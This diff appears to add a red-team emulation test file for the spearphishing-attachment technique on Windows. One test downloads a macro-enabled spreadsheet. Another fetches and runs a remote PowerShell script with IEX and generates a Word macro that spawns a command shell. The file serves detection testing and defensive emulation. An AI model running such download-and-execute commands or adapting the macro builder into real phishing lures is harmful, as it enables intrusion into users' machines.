@@ -1,0 +1,51 @@
+technique_id: T1566.001
+name: 'Phishing: Spearphishing Attachment'
+platform: windows
+tests:
+- name: Download Macro-Enabled Phishing Attachment
+  description: 'This native test downloads a macro enabled document from the native
+    Red Team GitHub repository, simulating an end user clicking a phishing link to
+    download the file.
+
+    The file "PhishingAttachment.xlsm" is downloaded to the %temp% directory.'
+  command: '$url = ''https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1566.001/bin/PhishingAttachment.xlsm''
+
+    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    Invoke-WebRequest -Uri $url -OutFile $env:TEMP\PhishingAttachment.xlsm
+
+    '
+  cleanup: 'Remove-Item $env:TEMP\PhishingAttachment.xlsm -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Word spawned a command shell and used an IP address in the command line
+  description: 'Word spawning a command prompt then running a command with an IP address
+    in the command line is an indicator of malicious activity.
+
+    Upon execution, CMD will be launched and ping 8.8.8.8.'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (iwr "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"
+    -UseBasicParsing)
+
+    $macrocode = "   Open `"#{jse_path}`" For Output As #1`n   Write #1, `"WScript.Quit`"`n   Close
+    #1`n   Shell`$ `"ping 8.8.8.8`"`n"
+
+    Invoke-MalDoc -macroCode $macrocode -officeProduct "#{ms_product}"
+
+    '
+  cleanup: 'Remove-Item #{jse_path} -ErrorAction Ignore
+
+    '
+  input_arguments:
+    jse_path:
+      description: 'Path for the macro to write out the "malicious" .jse file
+
+        '
+      type: string
+      default: C:\Users\Public\art.jse
+    ms_product:
+      description: Maldoc application Word or Excel
+      type: string
+      default: Word
